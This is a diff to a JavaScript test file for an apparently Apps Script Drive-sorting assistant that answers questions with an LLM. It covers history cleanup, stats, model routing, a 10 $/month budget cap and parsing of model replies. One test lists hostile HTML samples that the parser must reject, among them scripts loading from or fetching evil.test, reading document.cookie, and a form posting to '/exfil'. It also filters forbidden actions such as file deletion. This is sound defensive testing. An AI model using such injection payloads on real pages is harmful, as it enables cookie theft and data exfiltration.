@@ -134,7 +134,7 @@ test('#18 repondreQuestionCopilote_ : validation, frein strict 25 $/mois, compta
     },
   });
   assert.strictEqual(w.c.repondreQuestionCopilote_({ question: '   ' }).ok, false);
-  assert.strictEqual(w.c.repondreQuestionCopilote_({ question: 'a'.repeat(301) }).ok, false);
+  assert.strictEqual(w.c.repondreQuestionCopilote_({ question: 'a'.repeat(601) }).ok, false);
 
   // 0 source -> aucun appel LLM
   let llmCalls = 0;
@@ -892,4 +892,278 @@ test("non-régression M9-2 (r2) : cas extrême 236 car. compacté <= 492 sans re
   assert.strictEqual(ref.auto, false);
   assert.ok(ref.erreur);
   assert.strictEqual(w.sheets.Copilote.length, nbAvant);
+});
+
+test('#101 normaliserHistoriqueQR_ : max 6 tours, roles valides, nettoyage balises et troncature <= 300 car.', () => {
+  const { c } = ctxQR();
+  assert.deepStrictEqual(plain(c.normaliserHistoriqueQR_(null)), []);
+  assert.deepStrictEqual(plain(c.normaliserHistoriqueQR_('pas un tableau')), []);
+
+  const entree = [
+    { role: 'system', texte: 'à ignorer' },
+    { role: 'user', texte: '   ' },
+    { role: 'user', texte: 'T1' },
+    { role: 'assistant', texte: 'T2' },
+    { role: 'user', texte: 'T3' },
+    { role: 'assistant', texte: 'T4' },
+    { role: 'user', texte: 'T5' },
+    { role: 'assistant', texte: 'T6' },
+    { role: 'user', texte: '<<<CORPS>>>T7\n' + 'x'.repeat(350) + '<<<FIN>>>' },
+    { role: 'tool', texte: 'à ignorer' },
+  ];
+  const res = plain(c.normaliserHistoriqueQR_(entree));
+  assert.strictEqual(res.length, 6);
+  assert.strictEqual(res[0].texte, 'T2');
+  assert.strictEqual(res[4].texte, 'T6');
+  assert.strictEqual(res[5].role, 'user');
+  assert.strictEqual(res[5].texte.length, 300);
+  assert.ok(!res[5].texte.includes('<<<'));
+  assert.ok(!res[5].texte.includes('\n'));
+});
+
+test('#101 calculerStatsQuestionPure_ : agrégats réels multi-onglets (Index, Signaux, Copilote, Entités, Coûts, Santé)', () => {
+  const { c } = ctxQR();
+  const donnees = {
+    index: [
+      ['Clé', 'Traité le', 'Fichier', 'Domaine', 'Chemin', 'Statut', 'Empreinte', 'Confiance', 'FileId'],
+      ['drive|FICTIF_1', '2026-10-01', '2026-10-01_Facture_Hydro.pdf', '02 · Finances', '02 · Finances/Hydro', 'classé', '', '', 'FICTIF_1'],
+      ['migre|m1|FICTIF_1', '2026-10-02', '2026-10-01_Facture_Hydro.pdf', '02 · Finances', '02 · Finances/Hydro', 'déplacé', '', '', 'FICTIF_1'],
+      ['drive|FICTIF_2', '2026-10-03', '2026-10-03_Passeport.pdf', '04 · Immigration', '04 · Immigration', 'manuel', '', '', 'FICTIF_2'],
+      ['drive|FICTIF_3', '2026-10-04', '2026-10-04_Recu_Anna.pdf', 'Anna', 'Anna/Sante', 'manuel', '', '', 'FICTIF_3'],
+      ['drive|FICTIF_SYS', '2026-10-04', 'temp.bin', '_Technique', '_Technique', 'classé', '', '', 'FICTIF_SYS'],
+      ['m1|0|a.pdf|100', '2026-10-05', 'a.pdf', '02 · Finances', '00 · À vérifier', 'à vérifier', '', '', ''],
+      ['m2|0|b.pdf|200', '2026-10-06', 'b.pdf', '02 · Finances', '00 · À trier', 'erreur', '', '', ''],
+      ['epingle|FICTIF_1', '2026-10-06', '', '', '', 'actif', '', '', ''],
+    ],
+    signaux: [
+      ['FICTIF_1', 'Facture', 'Hydro-Exemple', '02 · Finances', '02 · Finances/Hydro', '2026-10-01', '', 120.5, 'CAD', '', '', ''],
+      { fileId: 'FICTIF_2', categorie: 'Passeport', fournisseur: 'IRCC', domaine: '04 · Immigration', dateExpiration: '2028-05-01' },
+      { fileId: 'FICTIF_3', categorie: 'Reçu clinique', fournisseur: 'Clinique', domaine: 'Anna', dateExpiration: '2027-01-15', montant: 95.25, devise: 'CAD', statutReclamation: 'a-reclamer' },
+    ],
+    copilote: [
+      { id: 'cop-1', type: 'cascade', statut: 'proposé' },
+      { id: 'cop-2', type: 'regle-auto', statut: 'auto' },
+      { id: 'cop-3', type: 'cascade', statut: 'ignoré' },
+    ],
+    entites: [
+      ['Domaine', 'Entité', 'Type', 'Statut'],
+      ['02 · Finances', 'Hydro-Exemple', 'organisme', 'validee'],
+      ['02 · Finances', 'AncienNom', 'organisme', 'rejetee'],
+    ],
+    couts: [
+      ['TOTAL LLM 2026-11', 24, 1.85, '100 %'],
+      ['tri-gmail', 18, 1.25, '67.6 %'],
+      ['pipeline', 6, 0.6, '32.4 %'],
+    ],
+  };
+
+  const st = plain(c.calculerStatsQuestionPure_(donnees));
+  assert.strictEqual(st.totalDocs, 3, 'FICTIF_1 dédupliqué + FICTIF_2 + FICTIF_3, _Technique exclu');
+  assert.deepStrictEqual(st.parDomaine, { '02 · Finances': 1, '04 · Immigration': 1, Anna: 1 });
+  assert.deepStrictEqual(st.statuts, { classe: 3, aVerifier: 1, erreur: 1 });
+  assert.strictEqual(st.factures.nb, 2);
+  assert.strictEqual(st.factures.total, 215.75);
+  assert.strictEqual(st.factures.devise, 'CAD');
+  assert.strictEqual(st.remboursements.nb, 1);
+  assert.strictEqual(st.remboursements.total, 95.25);
+  assert.strictEqual(st.expirations.length, 2);
+  assert.strictEqual(st.expirations[0].dateExpiration, '2027-01-15');
+  assert.strictEqual(st.expirations[1].dateExpiration, '2028-05-01');
+  assert.strictEqual(st.cartesActives, 2);
+  assert.strictEqual(st.reglesActives, 1);
+  assert.strictEqual(st.nbEntites, 1);
+  assert.strictEqual(st.coutMois.dollars, 1.85);
+  assert.strictEqual(st.coutMois.appels, 24);
+  assert.strictEqual(st.coutMois.budgetMax, 10);
+  assert.strictEqual(st.coutMois.postes.length, 2);
+
+  // Repli sur Santé!A2:A15 si Coûts est absent
+  const stSante = plain(c.calculerStatsQuestionPure_({
+    sante: [['Dernier passage OK : 2026-11-18 12:00'], ['Coût LLM 2026-11 : 2.34 $  (19 appels)  ·  cible < 10 $/mois  ✅']],
+  }));
+  assert.strictEqual(stSante.coutMois.dollars, 2.34);
+  assert.strictEqual(stSante.coutMois.appels, 19);
+});
+
+test('#101 estQuestionComplexeQR_ et construireVisuelRepliQR_ : routage modèle et visuels déterministes', () => {
+  const { c } = ctxQR();
+  for (const qCpx of [
+    'Fais-moi un dashboard de mes documents',
+    'Graphique de répartition par domaine',
+    'Tableau des prochaines expirations',
+    'Crée une mini-app simulateur de budget',
+    'Bilan complet de mes factures',
+    'Comparaison des postes IA ce mois-ci',
+    'Simulation de mes remboursements',
+  ]) {
+    assert.strictEqual(c.estQuestionComplexeQR_(qCpx), true, qCpx);
+  }
+  for (const qSimp of [
+    'Combien coûte ma facture Hydro-Exemple ?',
+    'Quand expire mon passeport ?',
+    'Où est rangé mon bail ?',
+  ]) {
+    assert.strictEqual(c.estQuestionComplexeQR_(qSimp), false, qSimp);
+  }
+
+  const stats = c.calculerStatsQuestionPure_({
+    index: [
+      ['drive|F1', '2026-10-01', '2026-10-01_Fac.pdf', '02 · Finances', '02 · Finances', 'classé', '', '', 'F1'],
+      ['drive|F2', '2026-10-02', '2026-10-02_Fac.pdf', '03 · Logement & véhicule', '03 · Logement & véhicule', 'classé', '', '', 'F2'],
+    ],
+    signaux: [{ fileId: 'F1', categorie: 'Facture', fournisseur: 'Hydro', domaine: '02 · Finances', dateExpiration: '2027-02-01', montant: 80, devise: 'CAD', statutReclamation: 'a-reclamer' }],
+    couts: [['TOTAL LLM 2026-11', 10, 1.5, '100 %'], ['tri-gmail', 10, 1.5, '100 %']],
+  });
+  const sources = [{ nom: '2026-10-01_Fac.pdf', chemin: '02 · Finances', date: '2026-10-01', lien: 'https://drive.google.com/file/d/F1/view', meta: { domaine: '02 · Finances', montant: '80 CAD' } }];
+
+  const vDash = plain(c.construireVisuelRepliQR_('Fais un dashboard global', sources, stats));
+  assert.strictEqual(vDash.type, 'dashboard');
+  assert.ok(vDash.kpis.length >= 4);
+  assert.strictEqual(vDash.graphique.variante, 'barre-h');
+  assert.ok(vDash.tableau.lignes.length >= 1);
+
+  const vAnneau = plain(c.construireVisuelRepliQR_('Camembert répartition par domaine', sources, stats));
+  assert.strictEqual(vAnneau.type, 'graphique');
+  assert.strictEqual(vAnneau.variante, 'anneau');
+  assert.strictEqual(vAnneau.series.length, 2);
+
+  const vBudget = plain(c.construireVisuelRepliQR_('Graphique du budget IA', sources, stats));
+  assert.strictEqual(vBudget.type, 'graphique');
+  assert.strictEqual(vBudget.unite, '$');
+
+  const vTab = plain(c.construireVisuelRepliQR_('Tableau des expirations', sources, stats));
+  assert.strictEqual(vTab.type, 'tableau');
+  assert.strictEqual(vTab.lignes[0][3], '2027-02-01');
+
+  assert.strictEqual(c.construireVisuelRepliQR_('Quand expire mon passeport ?', sources, stats), null);
+  assert.strictEqual(c.construireVisuelRepliQR_('Graphique par domaine', [], c.calculerStatsQuestionPure_({})), null);
+});
+
+test('#101 parserReponseAssistantPure_ : JSON markdown, validation visuel, assainissement mini-app et filtrage actions strict', () => {
+  const { c } = ctxQR();
+  const stats = c.calculerStatsQuestionPure_({
+    index: [['drive|F1', '2026-10-01', '2026-10-01_Fac.pdf', '02 · Finances', '02 · Finances', 'classé', '', '', 'F1']],
+  });
+  const sources = [{ nom: '2026-10-01_Fac.pdf', chemin: '02 · Finances', lien: 'https://drive.google.com/file/d/F1/view', meta: {} }];
+
+  // 1. JSON dans bloc markdown ```json avec mini-app autonome (avec xmlns SVG permis) + actions mixtes
+  const rawMd = 'Voici :\n```json\n' + JSON.stringify({
+    reponse: 'Voici ton simulateur.',
+    visuel: {
+      type: 'mini-app',
+      titre: 'Simulateur budget',
+      description: 'Calculateur local',
+      html: '<div><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16"><circle cx="8" cy="8" r="6"/></svg><p>Budget</p></div>',
+    },
+    actions: [
+      { type: 'creer-regle', libelle: 'Classer Hydro', params: { phrase: 'Si facture Hydro alors ranger dans 02 · Finances' } },
+      { type: 'creer-pack', libelle: 'Pack logement', params: { pack: 'logement', fileIds: ['F1'] } },
+      { type: 'ouvrir-vue', libelle: 'Ouvrir Finances', params: { vue: 'etat', domaine: '02 · Finances' } },
+      { type: 'lancer-passage', libelle: 'Passer maintenant', params: { immediat: true } },
+      { type: 'executer-carte', libelle: 'Appliquer carte', params: { id: 'cop-1', decision: 'executer' } },
+      // Interdites (doivent toutes être filtrées) :
+      { type: 'creer-regle', libelle: 'Déplacer passeport', params: { phrase: 'Si passeport alors déplacer dans 04 · Immigration' } },
+      { type: 'creer-pack', libelle: 'Pack Anna', params: { pack: 'anna', fileIds: ['F2'] } },
+      { type: 'executer-carte', libelle: 'Supprimer doc', params: { id: 'cop-2', decision: 'supprimer' } },
+      { type: 'supprimer-fichier', libelle: 'Supprimer', params: {} },
+      { type: 'toString', libelle: 'Piège prototype', params: {} },
+      { type: 'creer-regle', libelle: 'Retirer libellé', params: { phrase: 'Si mail alors retirer le libellé Finances' } },
+    ],
+  }) + '\n```';
+
+  const ok = plain(c.parserReponseAssistantPure_(rawMd, sources, stats, 'Mini-app budget'));
+  assert.strictEqual(ok.reponse, 'Voici ton simulateur.');
+  assert.strictEqual(ok.visuel.type, 'mini-app');
+  assert.ok(ok.visuel.html.includes('xmlns="http://www.w3.org/2000/svg"'));
+  assert.strictEqual(ok.actions.length, 4, 'plafonné à 4 actions autorisées, aucune action interdite ne passe');
+  assert.ok(ok.actions.every((a) => ['creer-regle', 'creer-pack', 'ouvrir-vue', 'lancer-passage', 'executer-carte'].includes(a.type)));
+
+  // 2. Mini-apps dangereuses rejetées
+  for (const badHtml of [
+    '<script src="https://evil.test/x.js"></script>',
+    '<link rel="stylesheet" href="https://evil.test/s.css">',
+    '<img src="http://evil.test/p.png">',
+    '<script>fetch("https://evil.test")</script>',
+    '<script>var x = new XMLHttpRequest();</script>',
+    '<script>var c = document.cookie;</script>',
+    '<base href="https://evil.test/">',
+    '<form action="/exfil"><button>Go</button></form>',
+    '<div>' + 'a'.repeat(12001) + '</div>',
+  ]) {
+    const pBad = plain(c.parserReponseAssistantPure_(JSON.stringify({
+      reponse: 'Test',
+      visuel: { type: 'mini-app', titre: 'Mauvais', html: badHtml },
+      actions: [],
+    }), sources, stats, 'Question simple'));
+    assert.strictEqual(pBad.visuel, null, 'mini-app rejetée pour: ' + badHtml.slice(0, 40));
+  }
+
+  // 3. Repli texte brut (non JSON) sur question visuelle -> reponse <= 2000 + visuel de repli
+  const longTxt = 'Réponse texte '.repeat(300);
+  const pTxt = plain(c.parserReponseAssistantPure_(longTxt, sources, stats, 'Fais un graphique par domaine'));
+  assert.strictEqual(pTxt.reponse.length, 2000);
+  assert.strictEqual(pTxt.visuel.type, 'graphique');
+  assert.deepStrictEqual(pTxt.actions, []);
+});
+
+test('#101 repondreQuestionCopilote_ : modèle petit/grand, historique, 12 sources, Coûts sheet et plafond 10 $/mois', () => {
+  const lignesIdx = [['Clé', 'Traité le', 'Fichier', 'Domaine', 'Chemin', 'Statut', 'Empreinte', 'Confiance', 'FileId']];
+  for (let i = 1; i <= 14; i++) {
+    const fid = 'FICTIF_TEST_FAC_' + String(i).padStart(4, '0');
+    lignesIdx.push(['drive|' + fid, '2026-10-' + String(i).padStart(2, '0'), '2026-10_Facture_Exemple_' + i + '.pdf', '02 · Finances', '02 · Finances/Exemple', 'classé', '', '', fid]);
+  }
+  const w = ctxQR({
+    sheets: {
+      Index: lignesIdx,
+      Coûts: [
+        ['Poste', 'Appels', 'Coût $', 'Part'],
+        ['TOTAL LLM 2026-11', 15, 2.4, '100 %'],
+        ['tri-gmail', 15, 2.4, '100 %'],
+      ],
+    },
+  });
+
+  const appels = [];
+  w.c.appelAnthropicTexte_ = (mod, sys, bloc, maxTok) => {
+    appels.push({ mod, sys, bloc, maxTok });
+    if (maxTok === 2200) {
+      return JSON.stringify({
+        reponse: 'Voici ton dashboard financier.',
+        visuel: { type: 'graphique', titre: 'Factures', variante: 'barre', series: [{ label: '02 · Finances', valeur: 14, ton: 'ok' }] },
+        actions: [{ type: 'ouvrir-vue', libelle: 'Voir Finances', params: { vue: 'etat' } }],
+      });
+    }
+    return JSON.stringify({ reponse: 'Tu as 14 factures Exemple.', visuel: null, actions: [] });
+  };
+
+  // Question simple -> gemini-3.5-flash-lite, maxTokens 700, jusqu'à 12 sources, historique injecté
+  const rSimple = plain(w.c.repondreQuestionCopilote_({
+    question: 'Combien ai-je de factures Exemple ?',
+    historique: [{ role: 'user', texte: 'Salut' }, { role: 'assistant', texte: 'Bonjour' }],
+  }));
+  assert.strictEqual(rSimple.ok, true);
+  assert.strictEqual(rSimple.llmUtilise, true);
+  assert.strictEqual(rSimple.modele, 'gemini-3.5-flash-lite');
+  assert.strictEqual(rSimple.sources.length, 12, 'QUESTIONS_MAX_SOURCES relevé à 12');
+  assert.strictEqual(appels[0].maxTok, 700);
+  assert.ok(appels[0].bloc.includes('Historique récent'));
+  assert.ok(appels[0].bloc.includes('"dollars":2.4'), 'coût réel lu depuis Coûts!A2:D40');
+
+  // Question complexe -> gemini-4-hydrogen, maxTokens 2200, visuel + actions
+  const rCpx = plain(w.c.repondreQuestionCopilote_({ question: 'Fais-moi un dashboard de mes factures Exemple' }));
+  assert.strictEqual(rCpx.ok, true);
+  assert.strictEqual(rCpx.modele, 'gemini-4-hydrogen');
+  assert.strictEqual(appels[1].maxTok, 2200);
+  assert.strictEqual(rCpx.visuel.type, 'graphique');
+  assert.strictEqual(rCpx.actions.length, 1);
+
+  // Plafond dur 10 $/mois -> modèle 'local', 0 appel LLM supplémentaire, visuel de repli déterministe
+  w.props['DriveAI_COUT_2026-11'] = JSON.stringify({ g4hin: 10000000, appels: 5 });
+  w.c.reinitialiserFreinBudget_();
+  const rPlafond = plain(w.c.repondreQuestionCopilote_({ question: 'Fais-moi un dashboard de mes factures Exemple' }));
+  assert.strictEqual(rPlafond.ok, true);
+  assert.strictEqual(rPlafond.llmUtilise, false);
+  assert.strictEqual(rPlafond.modele, 'local');
+  assert.strictEqual(rPlafond.visuel.type, 'dashboard');
+  assert.strictEqual(appels.length, 2, 'aucun appel LLM au-delà de 10 $/mois');
 });
